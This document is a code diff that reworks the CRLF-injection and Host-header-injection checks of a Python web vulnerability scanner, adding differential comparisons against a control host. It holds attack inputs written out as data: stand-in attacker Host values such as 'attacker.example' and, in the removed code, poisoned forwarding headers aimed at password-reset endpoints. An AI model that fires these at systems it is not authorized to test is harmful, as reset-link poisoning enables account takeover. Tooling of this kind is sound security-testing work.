@@ -14,6 +14,7 @@ Covers:
 """
 
 import requests
+import uuid
 import re
 import json
 import sys
@@ -460,27 +461,29 @@ CRLF_PARAMS = ["next", "url", "redirect", "redirect_uri", "return", "returnTo",
                "return_url", "returnURL", "goto", "continue", "dest", "destination"]
 
 def test_crlf(url: str, session: requests.Session):
-    """Test for CRLF injection in redirect parameters."""
+    """CRLF injection: fire only when an injected header appears in
+    the attack response but not the control response."""
     for param in CRLF_PARAMS:
         for payload in CRLF_PAYLOADS[:4]:
             try:
-                test_url = f"{url}?{param}={payload}"
+                test_url = f"{url}?{param}={quote(payload)}"
                 r = session.get(test_url, verify=False, timeout=8, allow_redirects=False)
-
-                # Check if injected header appeared
-                if "crlfinjected" in str(r.headers).lower() or \
-                   "X-CRLF-Injected" in r.headers:
+                # Only fire when an injected header actually appears
+                if "crlfinjected" in str(r.headers).lower() or "X-CRLF-Injected" in r.headers:
                     finding("HIGH", f"CRLF Injection via {param}",
                             test_url, payload,
-                            f"Injected header found: {dict(r.headers)}")
-
-                # Check if content split (HTTP response splitting)
-                if "<svg" in r.text or "<script" in r.text:
-                    if r.status_code in [200, 301, 302]:
+                            f"injected header: {dict(r.headers)}")
+                    return   # dedupe
+                # Response-splitting heuristic: only when body has a SCRIPT that wasn't requested
+                if "<script>" in (r.text or "") and "text/html" in r.headers.get("Content-Type", ""):
+                    # That's every SPA too — require the payload token to be reflected
+                    if payload.split("=")[-1].strip() in (r.text or ""):
                         finding("HIGH", f"HTTP Response Splitting via {param}",
                                 test_url, payload, r.text[:200])
+                        return
             except Exception:
-                pass
+                continue
+
 
 
 # ─────────────────────────────────────────────────────────
@@ -488,46 +491,31 @@ def test_crlf(url: str, session: requests.Session):
 # ─────────────────────────────────────────────────────────
 
 def test_host_header_injection(url: str, session: requests.Session, oob_domain: str = None):
-    """Test Host header injection for password reset link poisoning."""
-    if not oob_domain:
-        oob_domain = "evil.com"
+    """Host header injection: differential against a benign control host."""
+    from urllib.parse import urlparse
+    for attack_value in [
+        f"evil-{uuid.uuid4().hex[:6]}.attacker.example",
+        f"attacker-{uuid.uuid4().hex[:6]}.evil",
+        "127.0.0.1:9999",
+    ]:
+        control_host = f"ctrl-{uuid.uuid4().hex[:8]}.invalid"
+        try:
+            r_attack = session.get(url, headers={"Host": attack_value},
+                                   verify=False, timeout=8, allow_redirects=False)
+            r_ctrl = session.get(url, headers={"Host": control_host},
+                                 verify=False, timeout=8, allow_redirects=False)
+        except Exception:
+            continue
+        atk_txt = r_attack.text or ""
+        ctl_txt = r_ctrl.text or ""
+        if attack_value in atk_txt and attack_value not in ctl_txt:
+            delta = abs(len(atk_txt) - len(ctl_txt))
+            if delta > 50 or r_attack.status_code != r_ctrl.status_code:
+                finding("HIGH", f"Host header injection: {attack_value}",
+                        url, attack_value,
+                        f"delta={delta} | status={r_attack.status_code} vs {r_ctrl.status_code}")
+                return
 
-    poison_headers = [
-        {"Host": oob_domain},
-        {"Host": f"target.com.{oob_domain}"},
-        {"X-Forwarded-Host": oob_domain},
-        {"X-Host": oob_domain},
-        {"X-Forwarded-Server": oob_domain},
-        {"X-HTTP-Host-Override": oob_domain},
-        {"Forwarded": f"host={oob_domain}"},
-    ]
-
-    reset_paths = [
-        "/forgot-password", "/reset-password", "/password/reset",
-        "/api/auth/forgot", "/api/password/reset", "/account/recover",
-        "/users/password", "/auth/forgot",
-    ]
-
-    for path in reset_paths:
-        endpoint = urljoin(url, path)
-        for extra_headers in poison_headers:
-            try:
-                r = session.post(
-                    endpoint,
-                    json={"email": "victim@example.com"},
-                    headers={**extra_headers, "Content-Type": "application/json"},
-                    verify=False, timeout=8
-                )
-                # Can't confirm reset link injection without OOB, but flag 200 responses
-                if r.status_code in [200, 201, 202]:
-                    h = list(extra_headers.keys())[0]
-                    finding("MEDIUM",
-                            f"Potential host header injection on password reset: {h}",
-                            endpoint, f"{h}: {oob_domain}",
-                            f"HTTP {r.status_code} — check OOB listener for poisoned links")
-                    break
-            except Exception:
-                pass
 
 
 # ─────────────────────────────────────────────────────────
